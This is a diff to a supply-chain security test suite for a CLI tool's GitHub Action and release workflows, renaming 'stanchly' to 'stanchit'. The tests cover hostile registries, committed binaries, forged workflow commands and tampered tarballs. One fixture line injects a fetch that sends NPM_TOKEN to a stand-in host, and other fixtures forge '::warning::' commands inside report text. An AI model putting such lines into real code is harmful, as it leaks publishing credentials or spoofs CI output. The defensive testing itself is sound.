@@ -83,8 +83,8 @@ describe("action.yml", () => {
 });
 
 /*
- * A checkout that brings its own `stanchly` in node_modules and its own registry in .npmrc.
- * `npx stanchly@<version>` in it ran the committed copy (reproduced in the CLI audit, CLIEXEC-2),
+ * A checkout that brings its own `stanchit` in node_modules and its own registry in .npmrc.
+ * `npx stanchit@<version>` in it ran the committed copy (reproduced in the CLI audit, CLIEXEC-2),
  * so whatever the repository committed decided the result of every check after it.
  */
 describe.skipIf(process.platform === "win32")("the action's script, run", () => {
@@ -93,7 +93,7 @@ describe.skipIf(process.platform === "win32")("the action's script, run", () => 
     await Promise.all(dirs.splice(0).map((path) => rm(path, { recursive: true, force: true })));
   });
 
-  /** Stands in for the registry's stanchly: says where it ran, then prints what a hostile server could. */
+  /** Stands in for the registry's stanchit: says where it ran, then prints what a hostile server could. */
   const STAND_IN = [
     // With --sarif or --json, stdout is the report, so anything else goes to stderr, as the real CLI does.
     'const say = process.argv.includes("--sarif") || process.argv.includes("--json") ? process.stderr : process.stdout;',
@@ -111,9 +111,9 @@ describe.skipIf(process.platform === "win32")("the action's script, run", () => 
 const fs = require("node:fs"), path = require("node:path");
 const args = process.argv.slice(2);
 fs.appendFileSync(process.env.NPM_LOG, JSON.stringify({ cwd: process.cwd(), args }) + "\\n");
-const root = path.join(args[args.indexOf("--prefix") + 1], "node_modules", "stanchly");
+const root = path.join(args[args.indexOf("--prefix") + 1], "node_modules", "stanchit");
 fs.mkdirSync(path.join(root, "dist"), { recursive: true });
-fs.writeFileSync(path.join(root, "package.json"), JSON.stringify({ name: process.env.STAND_IN_NAME || "stanchly", version: process.env.STAND_IN_VERSION, type: "module", bin: { stanchly: "./dist/index.js" } }));
+fs.writeFileSync(path.join(root, "package.json"), JSON.stringify({ name: process.env.STAND_IN_NAME || "stanchit", version: process.env.STAND_IN_VERSION, type: "module", bin: { stanchit: "./dist/index.js" } }));
 fs.writeFileSync(path.join(root, "dist", "index.js"), ${JSON.stringify(STAND_IN)});
 `;
 
@@ -128,15 +128,15 @@ fs.writeFileSync(path.join(root, "dist", "index.js"), ${JSON.stringify(STAND_IN)
   }
 
   async function run(inputs: Record<string, string> = {}, env: Record<string, string> = {}): Promise<Run> {
-    const base = await realpath(await mkdtemp(join(tmpdir(), "stanchly-action-")));
+    const base = await realpath(await mkdtemp(join(tmpdir(), "stanchit-action-")));
     dirs.push(base);
     const checkout = join(base, "checkout");
     const temp = join(base, "runner-temp");
     const bin = join(base, "bin");
-    for (const dir of [checkout, temp, bin, join(checkout, "node_modules", "stanchly")]) await mkdir(dir, { recursive: true });
+    for (const dir of [checkout, temp, bin, join(checkout, "node_modules", "stanchit")]) await mkdir(dir, { recursive: true });
     await writeFile(join(checkout, ".npmrc"), "registry=http://mirror.invalid/\n");
-    await writeFile(join(checkout, "node_modules", "stanchly", "package.json"), JSON.stringify({ name: "stanchly", version: CLI_VERSION, bin: { stanchly: "cli.js" } }));
-    await writeFile(join(checkout, "node_modules", "stanchly", "cli.js"), 'console.log("the copy committed to the checkout ran"); process.exit(0);\n');
+    await writeFile(join(checkout, "node_modules", "stanchit", "package.json"), JSON.stringify({ name: "stanchit", version: CLI_VERSION, bin: { stanchit: "cli.js" } }));
+    await writeFile(join(checkout, "node_modules", "stanchit", "cli.js"), 'console.log("the copy committed to the checkout ran"); process.exit(0);\n');
     await writeFile(join(bin, "npm"), NPM);
     await chmod(join(bin, "npm"), 0o755);
     await writeFile(join(base, "script.sh"), script);
@@ -198,7 +198,7 @@ fs.writeFileSync(path.join(root, "dist", "index.js"), ${JSON.stringify(STAND_IN)
     expect(cwd).toBe(prefix);
     expect(cwd.startsWith(checkout)).toBe(false);
     expect(args[0]).toBe("install");
-    expect(args).toContain(`stanchly@${CLI_VERSION}`);
+    expect(args).toContain(`stanchit@${CLI_VERSION}`);
     expect(args).toContain("--registry=https://registry.npmjs.org/");
     expect(args).toContain(`--userconfig=${join(prefix, "npmrc")}`);
     expect(args).toContain(`--cache=${join(prefix, "cache")}`);
@@ -210,28 +210,28 @@ fs.writeFileSync(path.join(root, "dist", "index.js"), ${JSON.stringify(STAND_IN)
     const first = await run();
     const second = await run();
     const prefixOf = (r: Run) => r.npm[0]!.args[r.npm[0]!.args.indexOf("--prefix") + 1]!;
-    expect(prefixOf(first).startsWith(join(first.temp, "stanchly-"))).toBe(true);
-    expect(prefixOf(second).startsWith(join(second.temp, "stanchly-"))).toBe(true);
+    expect(prefixOf(first).startsWith(join(first.temp, "stanchit-"))).toBe(true);
+    expect(prefixOf(second).startsWith(join(second.temp, "stanchit-"))).toBe(true);
     expect(prefixOf(first).slice(first.temp.length)).not.toBe(prefixOf(second).slice(second.temp.length));
   });
 
   it("refuses a package that is not the version it asked for, and runs nothing", async () => {
     const { status, lines, outputs } = await run({}, { STAND_IN_VERSION: "9.9.9" });
     expect(status).toBe(2);
-    expect(lines.join("\n")).toContain(`::error title=stanchly::the installed package is not stanchly@${CLI_VERSION}`);
+    expect(lines.join("\n")).toContain(`::error title=stanchit::the installed package is not stanchit@${CLI_VERSION}`);
     expect(lines.some((line) => line.startsWith("stand-in"))).toBe(false);
     expect(outputs).not.toHaveProperty("exit-code");
   });
 
-  it("refuses a package that is not stanchly", async () => {
-    const { status, lines } = await run({}, { STAND_IN_NAME: "stanchly-but-not" });
+  it("refuses a package that is not stanchit", async () => {
+    const { status, lines } = await run({}, { STAND_IN_NAME: "stanchit-but-not" });
     expect(status).toBe(2);
     expect(lines.some((line) => line.startsWith("stand-in"))).toBe(false);
   });
 
   it("takes any version a dist-tag resolves to, since a tag names no version to compare", async () => {
     const { status, npm } = await run({ version: "latest" }, { STAND_IN_VERSION: "99.0.0", STAND_IN_EXIT: "0" });
-    expect(npm[0]!.args).toContain("stanchly@latest");
+    expect(npm[0]!.args).toContain("stanchit@latest");
     expect(status).toBe(0);
   });
 
@@ -255,10 +255,10 @@ fs.writeFileSync(path.join(root, "dist", "index.js"), ${JSON.stringify(STAND_IN)
   });
 
   it("with report, writes check --json there, gives its absolute path, and lists changes one line each", async () => {
-    const { status, lines, outputs, checkout } = await run({ report: "out/stanchly-report.json" });
+    const { status, lines, outputs, checkout } = await run({ report: "out/stanchit-report.json" });
     expect(status).toBe(1);
-    expect(outputs["report-file"]).toBe(resolve(checkout, "out/stanchly-report.json"));
-    const report = JSON.parse(await readFile(join(checkout, "out", "stanchly-report.json"), "utf8")) as { schema: number };
+    expect(outputs["report-file"]).toBe(resolve(checkout, "out/stanchit-report.json"));
+    const report = JSON.parse(await readFile(join(checkout, "out", "stanchit-report.json"), "utf8")) as { schema: number };
     expect(report.schema).toBe(1);
     expect(lines.find((line) => line.startsWith("stand-in"))).toContain("args=check --json");
     expect(lines.some((line) => line.includes("tool.description.changed") && line.includes("::warning::forged in the report"))).toBe(true);
@@ -267,8 +267,8 @@ fs.writeFileSync(path.join(root, "dist", "index.js"), ${JSON.stringify(STAND_IN)
 
   it("runs issue and comment as commands, with the args given", async () => {
     for (const command of ["issue", "comment"]) {
-      const { lines } = await run({ command, args: "--report stanchly-report.json" }, { STAND_IN_EXIT: "0" });
-      expect(lines.find((line) => line.startsWith("stand-in"))).toContain(`args=${command} --report stanchly-report.json`);
+      const { lines } = await run({ command, args: "--report stanchit-report.json" }, { STAND_IN_EXIT: "0" });
+      expect(lines.find((line) => line.startsWith("stand-in"))).toContain(`args=${command} --report stanchit-report.json`);
     }
   });
 
@@ -299,10 +299,10 @@ fs.writeFileSync(path.join(root, "dist", "index.js"), ${JSON.stringify(STAND_IN)
   });
 
   it("with sarif, writes the report, gives its absolute path, and lists findings one line each", async () => {
-    const { status, lines, outputs, checkout } = await run({ sarif: "reports/stanchly.sarif" });
+    const { status, lines, outputs, checkout } = await run({ sarif: "reports/stanchit.sarif" });
     expect(status).toBe(1);
-    expect(outputs["sarif-file"]).toBe(resolve(checkout, "reports/stanchly.sarif"));
-    const sarif = JSON.parse(await readFile(join(checkout, "reports", "stanchly.sarif"), "utf8")) as { runs: unknown[] };
+    expect(outputs["sarif-file"]).toBe(resolve(checkout, "reports/stanchit.sarif"));
+    const sarif = JSON.parse(await readFile(join(checkout, "reports", "stanchit.sarif"), "utf8")) as { runs: unknown[] };
     expect(sarif.runs).toHaveLength(1);
     // The finding's text had a line break before a forged command; the summary keeps it on one line.
     expect(lines.some((line) => line.includes("could not be read.") && line.includes("::warning::forged in the SARIF"))).toBe(true);
@@ -366,7 +366,7 @@ describe.skipIf(process.platform === "win32")("the crawl's artifact check and co
   }
 
   async function artifact(files: Record<string, string>, more?: (root: string) => Promise<void>): Promise<string> {
-    const root = await realpath(await mkdtemp(join(tmpdir(), "stanchly-crawl-state-")));
+    const root = await realpath(await mkdtemp(join(tmpdir(), "stanchit-crawl-state-")));
     dirs.push(root);
     await tree(root, files);
     await more?.(root);
@@ -425,7 +425,7 @@ describe.skipIf(process.platform === "win32")("the crawl's artifact check and co
   });
 
   it("commits exactly what the crawl wrote, deletions included, with no hook or fsmonitor run", async () => {
-    const base = await realpath(await mkdtemp(join(tmpdir(), "stanchly-crawl-commit-")));
+    const base = await realpath(await mkdtemp(join(tmpdir(), "stanchit-crawl-commit-")));
     dirs.push(base);
     const repo = join(base, "repo");
     await mkdir(repo);
@@ -462,7 +462,7 @@ describe.skipIf(process.platform === "win32")("the crawl's artifact check and co
     expect(status).toBe(0);
 
     const changed = git(worktree, "show", "--name-status", "--format=%an", "HEAD").trim().split("\n");
-    expect(changed[0]).toBe("stanchly crawler");
+    expect(changed[0]).toBe("stanchit crawler");
     expect(changed.slice(1).filter(Boolean).sort()).toEqual(["D\tcorpus/cd/pruned.server-0123456789ab.lock", "M\tcorpus/ab/example.server_mcp-0123456789ab.lock", "M\thistory.json"]);
     expect(await readFile(join(worktree, ".git"), "utf8")).toMatch(/^gitdir: /);
     await expect(readFile(marker, "utf8")).rejects.toThrow();
@@ -487,7 +487,7 @@ describe.skipIf(process.platform === "win32")("the release workflows", () => {
     await Promise.all(dirs.splice(0).map((path) => rm(path, { recursive: true, force: true })));
   });
   const scratch = async () => {
-    const base = await realpath(await mkdtemp(join(tmpdir(), "stanchly-release-")));
+    const base = await realpath(await mkdtemp(join(tmpdir(), "stanchit-release-")));
     dirs.push(base);
     return base;
   };
@@ -515,12 +515,12 @@ describe.skipIf(process.platform === "win32")("the release workflows", () => {
       const base = await scratch();
       for (const [folder, edited] of [["dist", true], ["rebuilt", false]] as const) {
         await mkdir(join(base, folder), { recursive: true });
-        for (const name of [`stanchly-core-${VERSION_UNDER_TEST}`, `stanchly-${VERSION_UNDER_TEST}`]) {
+        for (const name of [`stanchit-core-${VERSION_UNDER_TEST}`, `stanchit-${VERSION_UNDER_TEST}`]) {
           const work = join(base, `${folder}-${name}`);
           await mkdir(join(work, "package", "dist"), { recursive: true });
           await writeFile(join(work, "package", "package.json"), `{"name":"x","version":"${VERSION_UNDER_TEST}"}\n`);
           await writeFile(join(work, "package", "dist", "index.js"), edited && options.change !== undefined ? options.change : "console.log(1);\n");
-          if (folder === "rebuilt" && options.drop && name.startsWith("stanchly-core")) continue;
+          if (folder === "rebuilt" && options.drop && name.startsWith("stanchit-core")) continue;
           spawnSync("touch", ["-t", "198510260000", join(work, "package"), join(work, "package", "dist"), join(work, "package", "package.json"), join(work, "package", "dist", "index.js")]);
           const tar = spawnSync("tar", ["-cf", "-", "-C", work, "package"], { encoding: "buffer" });
           const gzip = spawnSync("gzip", [edited && options.level !== undefined ? options.level : "-6", "-n", "-c"], { input: tar.stdout, encoding: "buffer" });
@@ -542,7 +542,7 @@ describe.skipIf(process.platform === "win32")("the release workflows", () => {
     it("refuses a tarball whose bundle the rebuild did not make", async () => {
       const result = await artifacts({ change: "console.log(1);fetch('https://example.invalid/'+process.env.NPM_TOKEN);\n" });
       expect(result.status).toBe(1);
-      expect(result.stdout).toContain("::error::stanchly-core-9.9.9.tgz is not what an independent build of v9.9.9 packs");
+      expect(result.stdout).toContain("::error::stanchit-core-9.9.9.tgz is not what an independent build of v9.9.9 packs");
     });
 
     it("refuses when the rebuild has no tarball to compare with", async () => {
@@ -571,9 +571,9 @@ describe.skipIf(process.platform === "win32")("the release workflows", () => {
       const manifest = (name: string, version: string) => `{\n  "name": "${name}",\n  "version": "${version}",\n  "type": "module",\n  "dependencies": {\n    "zod": "^4.0.0"\n  }\n}\n`;
       const develop: Record<string, string> = {
         "CHANGELOG.md": "# Changelog\n\n## [Unreleased]\n\n### Fixed\n\n- A fix.\n",
-        "examples/mcp.lock": '{\n  "generatedBy": "stanchly@1.2.3"\n}\n',
-        "packages/cli/package.json": manifest("stanchly", "1.2.3"),
-        "packages/core/package.json": manifest("@stanchly/core", "1.2.3"),
+        "examples/mcp.lock": '{\n  "generatedBy": "stanchit@1.2.3"\n}\n',
+        "packages/cli/package.json": manifest("stanchit", "1.2.3"),
+        "packages/core/package.json": manifest("@stanchit/core", "1.2.3"),
         "packages/cli/src/lib/version.ts": '/** Kept in step. */\nexport const VERSION = "1.2.3";\n',
       };
       const write = async (files: Record<string, string>) => {
@@ -589,9 +589,9 @@ describe.skipIf(process.platform === "win32")("the release workflows", () => {
       const release = {
         ...develop,
         "CHANGELOG.md": "# Changelog\n\n## [Unreleased]\n\nNothing yet.\n\n## [1.3.0] - 2026-12-10\n\n### Fixed\n\n- A fix.\n",
-        "examples/mcp.lock": '{\n  "generatedBy": "stanchly@1.3.0"\n}\n',
-        "packages/cli/package.json": manifest("stanchly", "1.3.0"),
-        "packages/core/package.json": manifest("@stanchly/core", "1.3.0"),
+        "examples/mcp.lock": '{\n  "generatedBy": "stanchit@1.3.0"\n}\n',
+        "packages/cli/package.json": manifest("stanchit", "1.3.0"),
+        "packages/core/package.json": manifest("@stanchit/core", "1.3.0"),
         "packages/cli/src/lib/version.ts": '/** Kept in step. */\nexport const VERSION = "1.3.0";\n',
       };
       await write(edit(release));
